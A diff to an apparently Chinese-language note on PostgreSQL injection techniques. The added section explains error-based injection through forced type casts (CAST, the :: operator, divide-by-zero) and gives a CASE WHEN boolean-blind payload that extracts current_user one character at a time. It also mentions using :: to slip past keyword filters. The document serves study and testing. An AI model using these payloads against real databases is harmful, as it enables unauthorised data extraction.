@@ -318,7 +318,7 @@ FROM pg_stat_activity;
 
 ### 常用函数与使用
 
-## 一、字符串处理与数据聚合函数
+#### 一、字符串处理与数据聚合函数
 
 这类函数常用于数据提取、盲注逐字符探测以及在不使用单引号的情况下构造字符。
 
@@ -349,15 +349,40 @@ SELECT convert_from(decode('706f737467726573', 'hex'), 'UTF8');
 
 
 
+#### 二、报错注入与盲注常用函数
+
+PostgreSQL 没有 MySQL 中的 `updatexml()`、`extractvalue()` 或 `IF()` 函数，因此报错与盲注依赖截然不同的原生机制。
+
+
+##### 1. 报错注入：利用强类型转换冲突
+
+PostgreSQL 对数据类型检查极为严格，将非数字字符串强制转换为整数（`INT`）或数值（`NUMERIC`）时，引擎会直接抛出包含原始字符串内容的报错信息。
+
+例：
+```
+-- 方式一：标准 CAST 强转
+SELECT CAST((SELECT version()) AS INT);
+
+-- 方式二：PostgreSQL 特有的 :: 强转运算符（语法更隐蔽，常用于绕过关键字检测）
+SELECT (SELECT current_user)::int;
+
+-- 方式三：结合除零错误触发报错（常用于条件判断）
+SELECT 1 / (CASE WHEN (SELECT current_user) = 'postgres' THEN 0 ELSE 1 END);
+```
 
 
 
+##### 2. 布尔盲注：条件表达式
 
+PostgreSQL 使用标准的 `CASE WHEN` 替代 MySQL 的 `IF()`：
 
-
-
-
-
+例：
+```
+SELECT CASE 
+         WHEN ascii(substring(current_user FROM 1 FOR 1)) = 112 THEN 1 
+         ELSE 0 
+       END;
+```
 
 
 
